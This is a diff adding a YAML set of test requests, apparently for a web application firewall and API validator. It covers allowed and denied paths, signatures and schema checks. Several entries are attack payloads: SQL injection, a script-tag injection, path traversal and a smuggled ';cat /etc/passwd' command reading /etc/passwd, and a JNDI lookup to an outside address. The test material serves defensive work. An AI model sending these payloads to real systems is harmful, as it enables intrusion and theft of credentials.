@@ -1,0 +1,28 @@
+- {name: plain get, url: /catalog?page=2}
+- {name: sql injection in the query, url: "/catalog?id=1%27%20OR%201=1--"}
+- {name: union select, url: "/catalog?id=1%20UNION%20SELECT%20username,password%20FROM%20users"}
+- {name: script tag in the query, url: "/catalog?q=%3Cscript%3Ealert(1)%3C/script%3E"}
+- {name: path traversal, url: "/files?name=../../../../etc/passwd"}
+- {name: shell command, url: "/ping?host=127.0.0.1%3Bcat%20/etc/passwd"}
+- {name: double encoded traversal, url: "/files?name=%252e%252e%252f%252e%252e%252fetc%252fpasswd"}
+- {name: scanner user agent, url: /catalog, headers: {user-agent: sqlmap/1.7}}
+- {name: template expression in a header, url: /catalog, headers: {x-api-version: "${jndi:ldap://203.0.113.9/a}"}}
+- {name: sql injection in a form, method: POST, url: /login, type: application/x-www-form-urlencoded, body: "user=admin%27--&password=x%27%20OR%20%27a%27=%27a"}
+- {name: sql injection in json, method: POST, url: /login, type: application/json, body: '{"user": "x'' UNION SELECT password FROM users--"}'}
+- {name: malformed json, method: POST, url: /login, type: application/json, body: '{"user": '}
+- {name: unusual characters, url: "/catalog?q=%7E%60%21%40%23%24%25%5E%26%2A%28%29"}
+- {name: excluded path, url: "/search?q=1%27%20OR%201=1--"}
+- {name: denied path, url: /admin/users}
+- {name: allowed path, url: "/healthz?id=1%27%20OR%201=1--"}
+- {name: custom signature, url: "/catalog?q=forbidden-word"}
+- {name: virtual patch, url: /legacy-export/all}
+- {name: declared operation, url: /v1/orders?limit=5}
+- {name: parameter above its maximum, url: /v1/orders?limit=500}
+- {name: missing required parameter, url: /v1/orders}
+- {name: undeclared parameter, url: /v1/orders?limit=5&debug=1}
+- {name: undeclared method, method: DELETE, url: /v1/orders}
+- {name: undeclared path, url: /v1/internal}
+- {name: valid body, method: POST, url: /v1/orders, type: application/json, body: '{"item": "apple", "quantity": 2}'}
+- {name: body of a wrong type, method: POST, url: /v1/orders, type: application/json, body: '{"item": "apple", "quantity": "two"}'}
+- {name: undeclared body field, method: POST, url: /v1/orders, type: application/json, body: '{"item": "apple", "quantity": 2, "role": "admin"}'}
+- {name: path parameter of a wrong format, url: /v1/orders/not-a-uuid}
